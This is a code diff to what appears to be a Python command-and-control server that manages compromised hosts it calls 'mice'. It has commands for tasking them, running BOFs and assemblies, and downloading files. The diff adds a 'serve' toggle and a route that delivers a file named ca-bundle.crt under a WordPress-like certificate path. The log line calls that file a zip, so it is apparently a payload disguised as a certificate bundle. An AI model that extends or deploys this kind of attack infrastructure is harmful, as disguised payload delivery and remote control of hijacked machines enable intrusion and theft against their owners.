@@ -50,7 +50,10 @@ PORT = 443
 CERT_FILE = 'cert.pem'
 KEY_FILE = 'key.pem'
 PAYLOAD_KEY_FILE = 'key' 
+CA_BUNDLE_FILE = 'ca-bundle.crt'
+CA_BUNDLE_ROUTE = '/wp-includes/certificates/ca-bundle.crt'
 DOMAIN = "192.168.1.66"
+CA_BUNDLE_SERVING = False
 
 SESSION_PROMPT_TEMPLATE = "𓊆{}𓊇 ♛ ► "
 BASE_PROMPT = f"{home_logo} ► "
@@ -659,6 +662,10 @@ def _debug_c2_request(method, path, client_ip, route, tag=None, client_port=None
     )
 
 
+def _cwd_ca_bundle_path():
+    return os.path.join(os.getcwd(), CA_BUNDLE_FILE)
+
+
 _pending_lock = threading.Lock()
 _pending_anim_stop = threading.Event()
 _pending_anim_thread = None
@@ -877,6 +884,26 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 _pending_ui_sync(session)
 
         log(f"[grey39][⊹] Request: {self.path} from {self.client_address[0]}[/grey39]")
+
+        if self.path == CA_BUNDLE_ROUTE:
+            ca_bundle_path = _cwd_ca_bundle_path()
+            if CA_BUNDLE_SERVING and os.path.exists(ca_bundle_path):
+                log(f"[grey39][⊹] Serving Zip: {ca_bundle_path}[/grey39]")
+                with open(ca_bundle_path, "rb") as f:
+                    data = f.read()
+                self.send_response(200)
+                self.send_header('Content-type', 'application/x-pem-file')
+                self.send_header('Content-Length', len(data))
+                self.end_headers()
+                self.wfile.write(data)
+                return
+            if not CA_BUNDLE_SERVING:
+                log(f"[-] CA bundle route disabled: {CA_BUNDLE_ROUTE}")
+                self.send_error(404, "Not found")
+                return
+            log(f"[-] CA bundle not found: {ca_bundle_path}")
+            self.send_error(404, "File not found")
+            return
 
         if self.path == '/pages/1/static/file':
             if os.path.exists(PAYLOAD_KEY_FILE):
@@ -1205,7 +1232,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['mice', 'sessions', 'jobs', 'start', 'stop', 'use', 'back', 'reset', 'drop', 'modules', 'bofs', 'bof', 'task', 'execasm', 'download', 'debug', 'help', 'terminate', 's', 'q', 'logo', 'clear']
+COMMANDS = ['mice', 'sessions', 'jobs', 'start', 'stop', 'serve', 'use', 'back', 'reset', 'drop', 'modules', 'bofs', 'bof', 'task', 'execasm', 'download', 'debug', 'help', 'terminate', 's', 'q', 'logo', 'clear']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
@@ -1246,7 +1273,7 @@ def _get_prompt():
     return FormattedText(fragments)
 
 def command_input_thread():
-    global PROMPT_STYLE, CURRENT_SESSION_ID, DEBUG_C2_PATHS
+    global PROMPT_STYLE, CURRENT_SESSION_ID, DEBUG_C2_PATHS, CA_BUNDLE_SERVING
     all_words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) + list(BOFS.keys())
     pt_completer = WordCompleter(all_words, ignore_case=True)
     C2Handler._pt_completer = pt_completer
@@ -1284,6 +1311,7 @@ def command_input_thread():
                 console.print("[grey74]  jobs              - list listeners[/]")
                 console.print("[grey74]  start <job>       - start listener by job id or name[/]")
                 console.print("[grey74]  stop <job>        - stop listener by job id or name[/]")
+                console.print(f"[grey74]  serve             - verify {CA_BUNDLE_FILE} is available for {CA_BUNDLE_ROUTE}[/]")
                 console.print("[grey74]  use <token>       - select mouse (adj+noun id)[/]")
                 console.print("[grey74]  back              - deselect mouse[/]")
                 console.print("[grey74]  reset             - clear queues & fingerprint; new token (same IP)[/]")
@@ -1365,6 +1393,28 @@ def command_input_thread():
                     continue
                 ok, msg = _start_listener(listener) if base_cmd == 'start' else _stop_listener(listener)
                 console.print(msg, style="grey50" if ok or '[𝒊]' in msg else "red3")
+                continue
+
+            elif base_cmd == 'serve':
+                ca_bundle_path = _cwd_ca_bundle_path()
+                if CA_BUNDLE_SERVING:
+                    CA_BUNDLE_SERVING = False
+                    console.print(
+                        f"[𝒊] Stopped serving [grey58]{CA_BUNDLE_ROUTE}[/grey58]",
+                        style="grey50",
+                    )
+                elif os.path.exists(ca_bundle_path):
+                    CA_BUNDLE_SERVING = True
+                    console.print(
+                        f"[𝒊] Serving [sky_blue2]{ca_bundle_path}[/sky_blue2] at "
+                        f"[grey58]https://{DOMAIN}{CA_BUNDLE_ROUTE}[/grey58]",
+                        style="grey50",
+                    )
+                else:
+                    console.print(
+                        f"[-] {CA_BUNDLE_FILE} not found in current directory: {os.getcwd()}",
+                        style="red3",
+                    )
                 continue
 
             elif base_cmd == 'use':
